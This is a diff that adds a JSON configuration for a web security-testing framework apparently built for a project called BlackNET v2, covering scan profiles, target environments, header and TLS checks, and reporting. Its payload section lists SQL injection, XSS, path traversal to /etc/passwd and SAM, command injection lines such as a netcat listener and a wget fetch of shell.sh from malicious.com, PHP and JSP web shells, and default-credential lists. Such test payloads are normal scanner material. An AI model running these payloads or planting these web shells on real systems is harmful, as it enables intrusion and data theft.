@@ -1,0 +1,416 @@
+{
+  "security_testing_framework": {
+    "version": "2.0",
+    "description": "Comprehensive security testing configuration for BlackNET v2",
+    "last_updated": "2025-08-22"
+  },
+  "scan_configurations": {
+    "full_security_scan": {
+      "name": "Full Security Assessment",
+      "description": "Complete security assessment including all vulnerability types",
+      "scan_types": ["web", "ssl", "headers", "content", "subdomain", "port"],
+      "timeout": 300,
+      "max_concurrent_scans": 5,
+      "aggressive_mode": false
+    },
+    "quick_security_scan": {
+      "name": "Quick Security Check",
+      "description": "Fast security assessment for critical vulnerabilities",
+      "scan_types": ["web", "ssl", "headers"],
+      "timeout": 60,
+      "max_concurrent_scans": 10,
+      "aggressive_mode": false
+    },
+    "penetration_test": {
+      "name": "Penetration Testing",
+      "description": "Comprehensive penetration testing with aggressive payloads",
+      "scan_types": ["web", "ssl", "headers", "content"],
+      "timeout": 600,
+      "max_concurrent_scans": 3,
+      "aggressive_mode": true
+    }
+  },
+  "target_configurations": {
+    "local_development": {
+      "name": "Local Development Environment",
+      "description": "Testing configuration for local development",
+      "targets": [
+        "http://localhost:8000",
+        "http://localhost:8080",
+        "https://localhost:8443"
+      ],
+      "exclude_paths": [
+        "/debug",
+        "/test",
+        "/admin/test"
+      ],
+      "authentication": {
+        "type": "basic",
+        "credentials": {
+          "username": "test_user",
+          "password": "test_pass"
+        }
+      }
+    },
+    "staging_environment": {
+      "name": "Staging Environment",
+      "description": "Testing configuration for staging environment",
+      "targets": [
+        "https://staging.blacknet-v2.com",
+        "https://api.staging.blacknet-v2.com"
+      ],
+      "exclude_paths": [
+        "/health",
+        "/status"
+      ],
+      "authentication": {
+        "type": "bearer",
+        "token": "staging_token_here"
+      }
+    },
+    "production_environment": {
+      "name": "Production Environment",
+      "description": "CAUTION: Production environment testing",
+      "targets": [
+        "https://blacknet-v2.com",
+        "https://api.blacknet-v2.com"
+      ],
+      "exclude_paths": [
+        "/admin",
+        "/debug",
+        "/test"
+      ],
+      "authentication": {
+        "type": "none"
+      },
+      "rate_limiting": {
+        "requests_per_minute": 10,
+        "delay_between_requests": 6
+      }
+    }
+  },
+  "vulnerability_checks": {
+    "enabled_checks": [
+      "sql_injection",
+      "xss",
+      "csrf",
+      "directory_traversal",
+      "command_injection",
+      "file_upload",
+      "authentication_bypass",
+      "session_management",
+      "input_validation",
+      "ssl_tls",
+      "security_headers",
+      "information_disclosure",
+      "weak_cryptography",
+      "insecure_deserialization",
+      "server_misconfiguration",
+      "information_disclosure_headers",
+      "weak_password_policy",
+      "rate_limiting_bypass",
+      "cors_misconfiguration",
+      "clickjacking"
+    ],
+    "custom_checks": [
+      {
+        "name": "blacknet_specific_check",
+        "description": "Check for BlackNET-specific vulnerabilities",
+        "pattern": "blacknet.*vulnerability",
+        "severity": "high"
+      }
+    ]
+  },
+  "payloads": {
+    "sql_injection": [
+      "' OR '1'='1",
+      "'; DROP TABLE users; --",
+      "' UNION SELECT username, password FROM users; --",
+      "admin'--",
+      "' OR 1=1--",
+      "'; SELECT * FROM information_schema.tables; --",
+      "' AND (SELECT COUNT(*) FROM users) > 0; --",
+      "'; EXEC xp_cmdshell 'dir'; --",
+      "' OR EXISTS(SELECT * FROM users WHERE username='admin'); --"
+    ],
+    "xss": [
+      "<script>alert('xss')</script>",
+      "<img src=x onerror=alert('xss')>",
+      "javascript:alert('xss')",
+      "<svg onload=alert('xss')>",
+      "<iframe src='javascript:alert(\"xss\")'>",
+      "\"><script>alert('xss')</script>",
+      "'><script>alert('xss')</script>",
+      "<body onload=alert('xss')>",
+      "<input onfocus=alert('xss') autofocus>",
+      "<select onchange=alert('xss')><option>1</option></select>"
+    ],
+    "directory_traversal": [
+      "../../../etc/passwd",
+      "..\\..\\..\\windows\\system32\\config\\sam",
+      "../../../../../../etc/passwd",
+      "/etc/passwd",
+      "C:\\Windows\\System32\\config\\sam",
+      "file:///etc/passwd",
+      "php://filter/convert.base64-encode/resource=index.php",
+      "../../../windows/win.ini",
+      "..\\..\\..\\boot.ini",
+      "/proc/self/environ"
+    ],
+    "command_injection": [
+      "; ls -la",
+      "| cat /etc/passwd",
+      "`cat /etc/passwd`",
+      "$(cat /etc/passwd)",
+      "; id",
+      "| whoami",
+      "; uname -a",
+      "; ping -c 4 127.0.0.1",
+      "| nc -lvp 4444",
+      "; wget http://malicious.com/shell.sh"
+    ],
+    "file_upload": [
+      {
+        "filename": "shell.php",
+        "content": "<?php system($_GET['cmd']); ?>",
+        "content_type": "application/x-php"
+      },
+      {
+        "filename": "webshell.jsp",
+        "content": "<% Runtime.getRuntime().exec(request.getParameter(\"cmd\")); %>",
+        "content_type": "application/jsp"
+      },
+      {
+        "filename": "malicious.js",
+        "content": "eval(atob('YWxlcnQoJ1hTUycp'))",
+        "content_type": "application/javascript"
+      },
+      {
+        "filename": "script.py",
+        "content": "import os; os.system('cat /etc/passwd')",
+        "content_type": "text/x-python"
+      }
+    ]
+  },
+  "security_headers": {
+    "required_headers": {
+      "X-Content-Type-Options": "nosniff",
+      "X-Frame-Options": "DENY",
+      "X-XSS-Protection": "1; mode=block",
+      "Strict-Transport-Security": "max-age=31536000; includeSubDomains",
+      "Content-Security-Policy": "default-src 'self'",
+      "Referrer-Policy": "strict-origin-when-cross-origin",
+      "Permissions-Policy": "geolocation=(), microphone=(), camera=()",
+      "X-Permitted-Cross-Domain-Policies": "none"
+    },
+    "recommended_headers": {
+      "Expect-CT": "max-age=86400, enforce",
+      "Feature-Policy": "vibrate 'none'; geolocation 'none'",
+      "X-Download-Options": "noopen",
+      "X-DNS-Prefetch-Control": "off"
+    }
+  },
+  "ssl_configuration": {
+    "minimum_protocol": "TLSv1.2",
+    "minimum_cipher_strength": 128,
+    "certificate_checks": {
+      "validity_period": true,
+      "self_signed": false,
+      "expired": false,
+      "weak_signature": false
+    },
+    "cipher_suites": {
+      "blacklisted": [
+        "RC4",
+        "DES",
+        "3DES",
+        "MD5",
+        "SHA1"
+      ],
+      "recommended": [
+        "AES256-GCM-SHA384",
+        "AES128-GCM-SHA256",
+        "ECDHE-RSA-AES256-GCM-SHA384"
+      ]
+    }
+  },
+  "rate_limiting": {
+    "default_settings": {
+      "requests_per_minute": 60,
+      "burst_limit": 10,
+      "block_duration": 300
+    },
+    "endpoint_specific": {
+      "/login": {
+        "requests_per_minute": 5,
+        "burst_limit": 3,
+        "block_duration": 900
+      },
+      "/api": {
+        "requests_per_minute": 100,
+        "burst_limit": 20,
+        "block_duration": 300
+      }
+    }
+  },
+  "authentication_testing": {
+    "common_usernames": [
+      "admin",
+      "administrator",
+      "root",
+      "user",
+      "test",
+      "guest",
+      "manager",
+      "system",
+      "superuser"
+    ],
+    "common_passwords": [
+      "password",
+      "123456",
+      "admin",
+      "root",
+      "password123",
+      "admin123",
+      "qwerty",
+      "letmein",
+      "welcome",
+      "monkey"
+    ],
+    "brute_force_settings": {
+      "max_attempts": 3,
+      "lockout_duration": 1800,
+      "reset_after": 3600
+    }
+  },
+  "session_management": {
+    "checks": {
+      "session_fixation": true,
+      "session_hijacking": true,
+      "session_timeout": true,
+      "secure_cookie_flags": true,
+      "session_id_strength": true
+    },
+    "requirements": {
+      "session_id_length": 32,
+      "session_timeout": 1800,
+      "secure_flag": true,
+      "http_only_flag": true,
+      "same_site_flag": "strict"
+    }
+  },
+  "reporting": {
+    "formats": ["json", "xml", "html", "pdf"],
+    "severity_thresholds": {
+      "critical": 9.0,
+      "high": 7.0,
+      "medium": 4.0,
+      "low": 0.1
+    },
+    "risk_scoring": {
+      "base_score": 0,
+      "severity_weights": {
+        "critical": 10,
+        "high": 7,
+        "medium": 4,
+        "low": 1
+      },
+      "impact_multipliers": {
+        "confidentiality": 1.5,
+        "integrity": 1.3,
+        "availability": 1.2
+      }
+    },
+    "notification_settings": {
+      "email": {
+        "enabled": true,
+        "recipients": ["security@blacknet-v2.com"],
+        "threshold": "high"
+      },
+      "slack": {
+        "enabled": false,
+        "webhook_url": "",
+        "channel": "#security-alerts"
+      },
+      "webhook": {
+        "enabled": false,
+        "url": "",
+        "headers": {}
+      }
+    }
+  },
+  "compliance": {
+    "standards": {
+      "owasp_top_10": {
+        "enabled": true,
+        "version": "2021"
+      },
+      "pci_dss": {
+        "enabled": false,
+        "version": "4.0"
+      },
+      "hipaa": {
+        "enabled": false
+      },
+      "gdpr": {
+        "enabled": false
+      },
+      "iso_27001": {
+        "enabled": false
+      }
+    },
+    "custom_requirements": [
+      {
+        "name": "blacknet_security_policy",
+        "description": "BlackNET specific security requirements",
+        "checks": [
+          "encryption_at_rest",
+          "encryption_in_transit",
+          "audit_logging",
+          "access_control",
+          "data_classification"
+        ]
+      }
+    ]
+  },
+  "exclusions": {
+    "ip_addresses": [
+      "127.0.0.1",
+      "192.168.1.0/24",
+      "::1"
+    ],
+    "domains": [
+      "localhost",
+      "test.local",
+      "*.test.local"
+    ],
+    "paths": [
+      "/health",
+      "/status",
+      "/metrics",
+      "/debug",
+      "/test"
+    ],
+    "response_codes": [
+      404,
+      503
+    ]
+  },
+  "performance": {
+    "timeout_settings": {
+      "connection_timeout": 10,
+      "read_timeout": 30,
+      "total_timeout": 60
+    },
+    "concurrency": {
+      "max_workers": 10,
+      "queue_size": 100,
+      "batch_size": 50
+    },
+    "resource_limits": {
+      "max_memory": "1GB",
+      "max_cpu": "80%",
+      "max_disk": "10GB"
+    }
+  }
+}
